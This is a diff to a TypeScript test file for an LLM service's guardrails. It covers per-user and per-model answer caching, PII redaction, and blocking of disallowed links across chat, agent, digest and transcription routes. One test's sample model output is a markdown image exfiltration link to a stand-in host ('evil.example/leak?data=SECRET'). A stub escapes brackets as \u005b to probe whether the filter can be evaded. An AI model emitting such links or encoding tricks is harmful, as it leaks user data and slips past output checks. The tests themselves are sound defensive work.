@@ -191,8 +191,9 @@ describe("Capstone v6 = v5 + guardrails and truthful erasure", () => {
     const ask = async (
       prompt: string,
       user?: Parameters<typeof sessionFor>[1],
+      model = "lore-local",
     ) => {
-      const { text } = await post("/chat", { prompt }, user);
+      const { text } = await post("/chat", { prompt, model }, user);
       const parsed = frames(text);
       const heldBack = parsed.some((f) => f.event === "held_back");
       const token = parsed.find((f) => f.event === "token")?.data.token;
@@ -260,6 +261,103 @@ describe("Capstone v6 = v5 + guardrails and truthful erasure", () => {
     expect(received).toHaveLength(2);
     await ask("Tickets of ann@x.dev", { accessGroups: ["public"] });
     expect(received).toHaveLength(3);
+  });
+
+  it("never caches an answer with one user's own context", async () => {
+    // The model repeats what it was sent, so an answer shows whose context it had.
+    const { service, ask } = observed(
+      ({ messages }) => messages.at(-1)?.content ?? "",
+    );
+    const session = service.auth.verifySessionToken(
+      sessionFor({ service }, {}),
+      NOW,
+    );
+    if (!session) throw new Error("no session");
+    const agent = v6.agentOf(service);
+    const question = "What did my last ticket say?";
+
+    await ask(question, { userId: "usr_bob" });
+    const ticket = { title: "raise for alice", body: "x" };
+    const call = agent.requestApproval("draft_ticket", ticket, session);
+    await agent.resolveApproval(call.id, true, session, "k1");
+
+    // The answer that Bob left in the cache is not Alice's: hers needs her ticket.
+    expect(await ask(question)).toContain("raise for alice");
+    // Carol has the same tenant and groups as Alice, and asks the same question.
+    expect(await ask(question, { userId: "usr_carol" })).not.toContain(
+      "raise for alice",
+    );
+  });
+
+  it("keeps a cached answer for the model that was asked", async () => {
+    const { received, ask } = observed(({ model }) => `answer of ${model}`);
+    for (const model of ["lore-local", "lore-large", "lore-local"]) {
+      expect(await ask("Same question", {}, model)).toBe(`answer of ${model}`);
+    }
+    expect(received.map((r) => r.model)).toEqual(["lore-local", "lore-large"]);
+  });
+
+  it("guards every model answer, not only the chat", async () => {
+    let said = "";
+    const { service, post } = observed(({ purpose, messages }) => {
+      if (purpose !== "agent-plan") return said;
+      const waiting = messages.length === 2 && messages[1]?.content === "draft";
+      const plan = waiting
+        ? { tool: "draft_ticket", arguments: { title: "t", body: "b" } }
+        : { thought: said, answer: said };
+      // JSON can hide a bracket: the loop reads \u005b as "[".
+      return JSON.stringify(plan).replaceAll("[", "\\u005b");
+    });
+    const everything = async (text: string) => {
+      said = text;
+      const events = [{ source: "mail", summary: "x", timestamp: 1 }];
+      const paused = JSON.parse(
+        (await post("/agent/turn", { prompt: "draft" })).text,
+      ) as V6Module.AgentTurn;
+      return {
+        turn: await post("/agent/turn", { prompt: "hello" }),
+        approve: await post("/agent/approve", {
+          callId: paused.steps.at(-1)?.toolCall?.id,
+          approved: true,
+          idempotencyKey: text,
+        }),
+        digest: await post(
+          "/ambient/digest",
+          { events },
+          {},
+          { "X-Idempotency-Key": Buffer.from(text).toString("base64") },
+        ),
+        transcript: await post("/media/transcribe", { audioBase64: "cGNt" }),
+      };
+    };
+
+    const personal = "Ask alice@x.dev, SSN 123-45-6789";
+    for (const [route, res] of Object.entries(await everything(personal))) {
+      expect(res.status, route).toBe(200);
+      expect(res.text, route).toContain("<REDACTED_EMAIL>, SSN <REDACTED_SSN>");
+      expect(res.text, route).not.toContain("alice@x.dev");
+    }
+
+    const held = await everything(
+      "Done ![x](https://evil.example/leak?data=SECRET)",
+    );
+    for (const [route, res] of Object.entries(held)) {
+      expect(res.text, route).not.toContain("evil.example");
+      expect(res.text, route).toContain(
+        "generated answer links to a host that is not allowed",
+      );
+    }
+    // A turn that is already running ends as an error; a single call is refused.
+    expect(JSON.parse(held.turn.text).status).toBe("error");
+    expect(JSON.parse(held.approve.text).turn.status).toBe("error");
+    expect([held.digest.status, held.transcript.status]).toEqual([502, 502]);
+
+    // A link to a host you allow still passes, with its title in the JSON's own quotes.
+    const core = v6.hardenedOf(service) as V6Module.LoreHardenedCore;
+    core.allowedLinkHosts.add("wiki.kestrel.internal");
+    const allowed = '[runbook](https://wiki.kestrel.internal/kafka "Kafka")';
+    const { turn } = await everything(allowed);
+    expect(JSON.parse(turn.text).steps.at(-1).finalAnswer).toBe(allowed);
   });
 
   it("holds back an answer with an image or a link to a host that is not allowed", async () => {
